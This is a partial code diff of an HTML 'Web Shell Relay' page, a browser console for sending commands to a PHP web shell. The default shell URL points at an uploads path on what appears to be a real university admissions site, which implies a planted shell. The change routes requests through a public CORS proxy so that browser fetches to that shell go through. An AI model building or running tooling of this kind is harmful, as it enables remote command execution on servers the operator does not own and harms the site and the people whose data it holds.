@@ -11,14 +11,18 @@
   .prompt { color: #0ff; }
   .err { color: #f55; }
   .url-box { margin-bottom: 15px; background: #0a0a0a; border: 1px solid #333; padding: 10px; display: inline-block; }
+  label { font-size: 12px; color: #888; }
 </style>
 </head>
 <body>
 <h2>Web Shell Relay</h2>
 
 <div class="url-box">
+  <div style="margin-bottom:5px;">
+    <label><input type="checkbox" id="useProxy" checked> Use CORS proxy (fixes browser fetch errors)</label>
+  </div>
   <label for="shellUrl">Shell URL:</label><br>
-  <input type="text" id="shellUrl" placeholder="https://target.com/path/shell.php?cmd=" value="https://universitysolutions.in/admission/uploads/shell.php?cmd=">
+  <input type="text" id="shellUrl" placeholder="https://target.com/shell.php?cmd=" value="https://universitysolutions.in/admission/uploads/shell.php?cmd=">
   <button onclick="saveUrl()">Save URL</button>
 </div>
 
@@ -33,12 +37,19 @@
 </div>
 
 <script>
+const PROXY = 'https://api.allorigins.win/raw?url=';
 const urlInput = document.getElementById('shellUrl');
+const proxyCheck = document.getElementById('useProxy');
 const out = document.getElementById('output');
 const cmdInput = document.getElementById('cmd');
 
 function getUrl() {
-  return urlInput.value.trim();
+  let u = urlInput.value.trim();
+  if (!u) return '';
+  if (proxyCheck.checked && !u.startsWith(PROXY)) {
+    u = PROXY + encodeURIComponent(u);
+  }
+  return u;
 }
 
 function saveUrl() {
